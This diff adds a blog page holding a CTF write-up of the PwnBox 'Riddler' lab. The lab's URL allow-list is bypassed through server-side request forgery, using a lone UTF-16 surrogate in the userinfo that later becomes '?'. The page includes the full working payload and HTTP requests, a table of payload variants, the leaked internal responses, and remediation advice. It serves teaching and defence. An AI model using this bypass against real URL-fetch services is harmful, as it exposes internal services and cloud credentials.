@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Riddler: SSRF allow-list bypass via Unicode surrogate question-mark conversion</title>
+<meta name="description" content="A PwnBox SSRF lab where a lone UTF-16 surrogate in the URL userinfo was converted to a replacement character and then a question mark, truncating the authority to localhost:3000.">
+<meta name="author" content="Hamid Reza Anami">
+<meta name="application-name" content="H2">
+<meta name="robots" content="index, follow">
+<meta name="format-detection" content="telephone=no, address=no, email=no">
+<meta property="og:title" content="Riddler: SSRF allow-list bypass via Unicode surrogate question-mark conversion">
+<meta property="og:description" content="A PwnBox SSRF lab where a lone UTF-16 surrogate in the URL userinfo was converted to a replacement character and then a question mark, truncating the authority to localhost:3000.">
+<meta property="og:url" content="https://cageuser01-svg.github.io/h2blog/ctf-writeups/riddler-ssrf/">
+<meta property="og:site_name" content="H2">
+<meta property="og:type" content="website">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:creator" content="@l1unter">
+<meta name="twitter:title" content="Riddler: SSRF allow-list bypass via Unicode surrogate question-mark conversion">
+<meta name="twitter:description" content="A PwnBox SSRF lab where a lone UTF-16 surrogate in the URL userinfo was converted to a replacement character and then a question mark, truncating the authority to localhost:3000.">
+<link rel="canonical" href="https://cageuser01-svg.github.io/h2blog/ctf-writeups/riddler-ssrf/">
+<link rel="icon" href="../../assets/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/InterVariable.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../theme.css">
+</head>
+<body>
+<div class="reading-progress" aria-hidden="true"><div class="reading-progress-bar"></div></div>
+<main class="site-main">
+<div class="article-outer">
+<div class="article-shell">
+<div data-article-page="true" class="article-page-wrap">
+<div class="page-fade-in">
+<article class="article-page article-page-flat">
+<header class="article-header">
+<h1 class="article-title">Riddler: SSRF allow-list bypass via Unicode surrogate question-mark conversion</h1>
+<time class="article-date" datetime="2026-12-30">December 30, 2026</time>
+<a class="article-source" href="https://pwnbox.io/challenges/riddler" target="_blank" rel="noopener noreferrer">Source: pwnbox.io/challenges/riddler</a>
+</header>
+<div class="article-prose">
+<p>Riddler was a PwnBox SSRF lab split into four rooms. The goal was to reach a hidden service on <code class="inline-code" dir="ltr">localhost:3000</code> through a URL-fetch endpoint that only accepted <code class="inline-code" dir="ltr">riddler.pwnbox.io</code>, and recover the flag.</p>
+<p><strong>Result:</strong> the winning JSON body was <code class="inline-code" dir="ltr">{&quot;url&quot;:&quot;http://localhost:3000\udc2a@riddler.pwnbox.io/&quot;}</code> where <code class="inline-code" dir="ltr">\udc2a</code> is a literal JSON escape for a lone low surrogate. The validator saw the allowed host <code class="inline-code" dir="ltr">riddler.pwnbox.io</code> after <code class="inline-code" dir="ltr">@</code>; a downstream parser turned the unpaired surrogate into the U+FFFD replacement character and simplified it to <code class="inline-code" dir="ltr">?</code>, so the URL actually fetched had authority <code class="inline-code" dir="ltr">localhost:3000</code>. The internal HQ response leaked the final room path, which returned <code class="inline-code" dir="ltr">pwnbox{&lt;redacted&gt;}</code>.</p>
+<h2 class="mdx-heading mdx-heading-level-1" id="room-one-and-room-two"><button type="button" class="heading-copy-button" aria-label="Copy link to this section" data-anchor="room-one-and-room-two"><span class="heading-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-link" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-check" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg></span>Room one and room two<span class="sr-only" role="status" aria-live="polite"></span></button></h2>
+<p><code class="inline-code" dir="ltr">GET /</code> returned the first room: &quot;Enter the date of a special day as the password&quot;, with the hint &quot;(Psst, spoiler: it&#x27;s your own day, Batty!)&quot;. The password was <code class="inline-code" dir="ltr">September19</code>.</p>
+<p>Posting <code class="inline-code" dir="ltr">password=September19</code> to the room-one route <code class="inline-code" dir="ltr">/riddle-&lt;hash&gt;</code> redirected to room two, <code class="inline-code" dir="ltr">/torture-&lt;hash&gt;</code>. The room-two loader fetched <code class="inline-code" dir="ltr">/assets/fx-&lt;hash&gt;.js</code>. That script exposed two arrays:</p>
+<pre><code class="language-javascript">var C = {
+  bank: [&quot;5fc4&quot;, &quot;d5b0&quot;, &quot;22da&quot;, &quot;7c92&quot;, &quot;1c7e&quot;, &quot;40d2&quot;, &quot;b13e&quot;, &quot;5405&quot;],
+  ns: [&quot;/&quot;, &quot;a&quot;, &quot;s&quot;, &quot;k&quot;, &quot;-&quot;]
+};
+var next = C.ns.join(&quot;&quot;) + C.bank.join(&quot;&quot;);
+</code></pre>
+<p>The arrays are re-seeded per build, so room two has to be parsed each time. Joining them gave the room-three route <code class="inline-code" dir="ltr">/ask-&lt;hash&gt;</code>.</p>
+<h2 class="mdx-heading mdx-heading-level-1" id="the-room-three-api"><button type="button" class="heading-copy-button" aria-label="Copy link to this section" data-anchor="the-room-three-api"><span class="heading-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-link" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-check" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg></span>The room three API<span class="sr-only" role="status" aria-live="polite"></span></button></h2>
+<p>Room three&#x27;s riddle pointed straight at the target:</p>
+<blockquote>If I was <code class="inline-code" dir="ltr">localhost:3000</code>, you had to request me? But you know? You can&#x27;t reach me baby?</blockquote>
+<p>The page contained a form that posted JSON <code class="inline-code" dir="ltr">{&quot;url&quot;:&quot;...&quot;}</code> to <code class="inline-code" dir="ltr">/ask-&lt;hash&gt;/api/v1/where_is_riddler</code>. The API required the session cookie plus <code class="inline-code" dir="ltr">Origin</code> and <code class="inline-code" dir="ltr">Referer</code> headers, and returned:</p>
+<ul><li><code class="inline-code" dir="ltr">asked</code> — the host the request resolved to;</li><li><code class="inline-code" dir="ltr">status</code> — the status of the fetched response;</li><li><code class="inline-code" dir="ltr">body</code> — the fetched body;</li><li><code class="inline-code" dir="ltr">error</code> — why the URL was rejected.</li></ul>
+<p>The normal request was accepted:</p>
+<pre><code class="language-http">POST /ask-&lt;hash&gt;/api/v1/where_is_riddler HTTP/1.1
+Host: riddler-&lt;instance&gt;.pwnbox-lab.com
+Content-Type: application/json
+Origin: https://riddler-&lt;instance&gt;.pwnbox-lab.com
+Referer: https://riddler-&lt;instance&gt;.pwnbox-lab.com/ask-&lt;hash&gt;
+
+{&quot;url&quot;:&quot;http://riddler.pwnbox.io/&quot;}
+</code></pre>
+<p>It returned the 250-byte front-desk decoy:</p>
+<pre><code class="language-text">    THE RIDDLER -- FRONT DESK
+    -------------------------
+
+    Nobody is home, Batman.
+
+    Did you really think I would publish my address? I am somewhere
+    much closer to you than this. Somewhere you cannot reach.
+
+    Ask again. Ask better. ?
+</code></pre>
+<p>Requesting the internal host directly was blocked with <code class="inline-code" dir="ltr">{&quot;ok&quot;:false,&quot;asked&quot;:&quot;localhost&quot;,&quot;error&quot;:&quot;I only ever answer at riddler.pwnbox.io. You asked someone else.&quot;}</code>. The page&#x27;s JavaScript also noted that the first response lines show &quot;which host the allow-list saw, and which one the fetcher dialled&quot; — so the task was to make those two disagree.</p>
+<h2 class="mdx-heading mdx-heading-level-1" id="the-surrogate-replacement-character-chain"><button type="button" class="heading-copy-button" aria-label="Copy link to this section" data-anchor="the-surrogate-replacement-character-chain"><span class="heading-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-link" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-check" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg></span>The surrogate → replacement character → <code class="inline-code" dir="ltr">?</code> chain<span class="sr-only" role="status" aria-live="polite"></span></button></h2>
+<p>An allow-list URL bypass needs one parser to see the allowed host and the fetcher to see the internal host. Earlier attempts focused on normal URL-parser differentials (userinfo, backslash, percent/HTML/Unicode encodings, multi-<code class="inline-code" dir="ltr">@</code>, decoder chains), but validation and fetching agreed on the host for all of those.</p>
+<p>A less common parser differential lives in UTF-16 surrogates. Surrogates are only valid as a low+high pair (as used by emoji). An unpaired surrogate in a string is invalid UTF-16; some parsers replace it with the U+FFFD replacement character, and some downstream parsers simplify U+FFFD to a plain <code class="inline-code" dir="ltr">?</code>. In a URL, <code class="inline-code" dir="ltr">?</code> terminates the authority and starts the query string.</p>
+<p>That gave the payload shape <code class="inline-code" dir="ltr">http://localhost:3000&lt;X&gt;@riddler.pwnbox.io/</code> with the lone surrogate as <code class="inline-code" dir="ltr">&lt;X&gt;</code>. The JSON had to contain the literal escape <code class="inline-code" dir="ltr">\udc2a</code> so the JSON parser produced a lone surrogate in the JavaScript string — not an actual U+FFFD character:</p>
+<pre><code class="language-http">POST /ask-&lt;hash&gt;/api/v1/where_is_riddler HTTP/1.1
+Host: riddler-&lt;instance&gt;.pwnbox-lab.com
+Content-Type: application/json
+Origin: https://riddler-&lt;instance&gt;.pwnbox-lab.com
+Referer: https://riddler-&lt;instance&gt;.pwnbox-lab.com/ask-&lt;hash&gt;
+
+{&quot;url&quot;:&quot;http://localhost:3000\udc2a@riddler.pwnbox.io/&quot;}
+</code></pre>
+<p>The API returned <code class="inline-code" dir="ltr">ok: true</code>, <code class="inline-code" dir="ltr">asked: &quot;localhost:3000&quot;</code>, <code class="inline-code" dir="ltr">status: 200</code>, and the internal service body instead of the front desk:</p>
+<pre><code class="language-text">    ?  R I D D L E R   H Q  ?        127.0.0.1:3000
+    ----------------------------------------------------
+
+    Well, well, well.
+
+    Nobody has ever knocked on this door, Batman. It is not on a map,
+    it is not in a list, and it does not answer to anything outside
+    this machine. And yet here you are.
+
+    A question mark got you in.
+    Of course it did. I AM the question mark.
+
+    Your last room:
+
+        /answer-&lt;hash&gt;
+</code></pre>
+<p>The controls pinned down the boundary:</p>
+<p>| Payload modifier | Result | | --- | --- | | <code class="inline-code" dir="ltr">\udc2a</code> (lone low surrogate) | <code class="inline-code" dir="ltr">200</code>, <code class="inline-code" dir="ltr">asked: &quot;localhost:3000&quot;</code>, internal HQ body | | <code class="inline-code" dir="ltr">\ud83d</code> (lone high surrogate) | <code class="inline-code" dir="ltr">200</code>, <code class="inline-code" dir="ltr">asked: &quot;localhost:3000&quot;</code>, internal HQ body | | <code class="inline-code" dir="ltr">\udc2a\udc2a</code> (repeated lone low surrogate) | <code class="inline-code" dir="ltr">200</code>, <code class="inline-code" dir="ltr">asked: &quot;localhost:3000&quot;</code>, internal HQ body | | <code class="inline-code" dir="ltr">\ufffd</code> (explicit U+FFFD) | front-desk decoy, <code class="inline-code" dir="ltr">asked: &quot;riddler.pwnbox.io:80&quot;</code> | | <code class="inline-code" dir="ltr">%EF%BF%BD</code> (percent-encoded U+FFFD) | front-desk decoy, <code class="inline-code" dir="ltr">asked: &quot;riddler.pwnbox.io:80&quot;</code> | | <code class="inline-code" dir="ltr">http://localhost:3000/riddler.pwnbox.io/</code> | <code class="inline-code" dir="ltr">400</code>, <code class="inline-code" dir="ltr">asked: &quot;localhost&quot;</code>, host error |</p>
+<p>Why only the lone surrogate worked: the explicit replacement character is already an ordinary character and does not go through the unpaired-surrogate conversion. The unpaired surrogate is accepted by validation, then gets replaced and simplified to <code class="inline-code" dir="ltr">?</code> on the way to the fetcher.</p>
+<h2 class="mdx-heading mdx-heading-level-1" id="final-room-and-flag"><button type="button" class="heading-copy-button" aria-label="Copy link to this section" data-anchor="final-room-and-flag"><span class="heading-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-link" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-check" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg></span>Final room and flag<span class="sr-only" role="status" aria-live="polite"></span></button></h2>
+<p>Fetching the disclosed <code class="inline-code" dir="ltr">/answer-&lt;hash&gt;</code> path in the solved session returned the final &quot;Solved&quot; page with the flag <code class="inline-code" dir="ltr">pwnbox{&lt;redacted&gt;}</code>. The flavour text gave the Riddler&#x27;s coordinates (<code class="inline-code" dir="ltr">33°51′25.8″S 151°12′54.3″E</code>) and date (September 19th, 2026).</p>
+<h2 class="mdx-heading mdx-heading-level-1" id="impact"><button type="button" class="heading-copy-button" aria-label="Copy link to this section" data-anchor="impact"><span class="heading-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-link" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-check" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg></span>Impact<span class="sr-only" role="status" aria-live="polite"></span></button></h2>
+<p>The public URL-fetch endpoint reached an internal-only service on loopback (<code class="inline-code" dir="ltr">127.0.0.1:3000</code>) despite a host allow-list for <code class="inline-code" dir="ltr">riddler.pwnbox.io</code>, returned the internal response body, and exposed the path to the final room. In a real application this is a full SSRF: internal services, admin interfaces, and cloud metadata endpoints can be requested with the application&#x27;s network position.</p>
+<h2 class="mdx-heading mdx-heading-level-1" id="root-cause"><button type="button" class="heading-copy-button" aria-label="Copy link to this section" data-anchor="root-cause"><span class="heading-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-link" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-check" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg></span>Root cause<span class="sr-only" role="status" aria-live="polite"></span></button></h2>
+<p>The allow-list validation and the fetch processing stage parsed the URL differently. The validator saw the allowed host <code class="inline-code" dir="ltr">riddler.pwnbox.io</code> after <code class="inline-code" dir="ltr">@</code> and accepted the unpaired UTF-16 surrogate in the userinfo. A downstream parser/processor converted the lone surrogate to U+FFFD and simplified it to <code class="inline-code" dir="ltr">?</code>, which terminated the authority at <code class="inline-code" dir="ltr">localhost:3000</code>; the fetcher then connected to <code class="inline-code" dir="ltr">127.0.0.1:3000</code> with <code class="inline-code" dir="ltr">@riddler.pwnbox.io/</code> left in the query/path. The API also returned the raw internal response body to the client.</p>
+<h2 class="mdx-heading mdx-heading-level-1" id="remediation"><button type="button" class="heading-copy-button" aria-label="Copy link to this section" data-anchor="remediation"><span class="heading-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-link" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-check" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg></span>Remediation<span class="sr-only" role="status" aria-live="polite"></span></button></h2>
+<ul><li>Reject unpaired UTF-16 surrogates and ill-formed UTF-8 during JSON and URL parsing; fail closed instead of substituting replacement characters.</li><li>Parse the URL once with a single standards-compliant parser, validate the exact parsed hostname and port, and fetch the same serialized URL. Avoid a second parser or decoder in the fetch path.</li><li>Reject userinfo (<code class="inline-code" dir="ltr">@</code>) and control characters in host inputs. Resolve the hostname and block loopback, private, link-local, and metadata addresses after validation; pin the validated IP and revalidate redirects.</li><li>Do not return raw internal response bodies in API responses.</li></ul>
+<h2 class="mdx-heading mdx-heading-level-1" id="conclusion"><button type="button" class="heading-copy-button" aria-label="Copy link to this section" data-anchor="conclusion"><span class="heading-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-link" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="icon-check" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg></span>Conclusion<span class="sr-only" role="status" aria-live="polite"></span></button></h2>
+<p>The Riddler&#x27;s question-mark theme was the clue: a lone UTF-16 surrogate in the userinfo made the validator see <code class="inline-code" dir="ltr">riddler.pwnbox.io</code> while the fetcher resolved the authority to <code class="inline-code" dir="ltr">localhost:3000</code>. That turned the room-three URL check into an internal HQ disclosure and led to the final flag.</p>
+<pre><code class="language-text">Room 1: password September19
+  └─ Room 2: fx-*.js → ns.join(&quot;&quot;) + bank.join(&quot;&quot;) = /ask-&lt;hash&gt;
+        └─ POST /api/v1/where_is_riddler
+              {&quot;url&quot;:&quot;http://localhost:3000\udc2a@riddler.pwnbox.io/&quot;}
+                ├─ validator parser: sees @riddler.pwnbox.io → allowed host
+                └─ downstream processor: lone surrogate → U+FFFD → ?
+                      └─ authority ends at localhost:3000 → fetch 127.0.0.1:3000
+                            └─ HQ body leaks /answer-&lt;hash&gt;
+                                  └─ GET /answer-&lt;hash&gt; → pwnbox{&lt;redacted&gt;}
+</code></pre>
+</div>
+</article>
+</div>
+<div class="back-wrap"><a class="back-link" href="../"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="back-icon" aria-hidden="true"><path d="m12 19-7-7 7-7"></path><path d="M19 12H5"></path></svg> ctf-writeups</a></div>
+</div>
+</div>
+</div>
+</main>
+<script src="../../assets/vendor/highlight.min.js" defer></script>
+<script src="../../assets/vendor/hljs-http.min.js" defer></script>
+<script src="../../assets/site.js" defer></script>
+</body>
+</html>
